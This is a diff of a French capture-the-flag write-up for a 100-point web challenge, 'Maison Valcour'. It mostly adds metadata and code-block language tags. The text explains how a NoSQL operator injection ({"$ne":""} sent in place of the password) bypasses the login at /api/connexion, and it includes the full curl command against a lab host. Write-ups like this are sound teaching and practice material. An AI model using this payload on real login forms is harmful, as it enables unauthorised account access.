@@ -1,6 +1,8 @@
 # Maison Valcour, writeup
 
-Web - 100 points
+**Catégorie :** Web
+**Points :** 100
+**Auteur :** Loufa
 
 ## Résumé
 
@@ -10,7 +12,7 @@ Le formulaire de connexion envoie ses champs en JSON directement dans une requê
 
 La page `/contact` donne les adresses de l'équipe, dont `e.valcour@maison-valcour.ndh` pour le dirigeant. L'identifiant de connexion est la partie avant le `@`. Dans l'onglet Réseau, la connexion envoie :
 
-```
+```text
 POST /api/connexion
 {"identifiant":"e.valcour","mdp":"..."}
 ```
@@ -19,7 +21,7 @@ POST /api/connexion
 
 Le serveur ne vérifie pas le type des valeurs reçues. On envoie un objet à la place du mot de passe :
 
-```
+```bash
 curl -c jar -H 'Content-Type: application/json' \
      -d '{"identifiant":"e.valcour","mdp":{"$ne":""}}' \
      http://cible/api/connexion
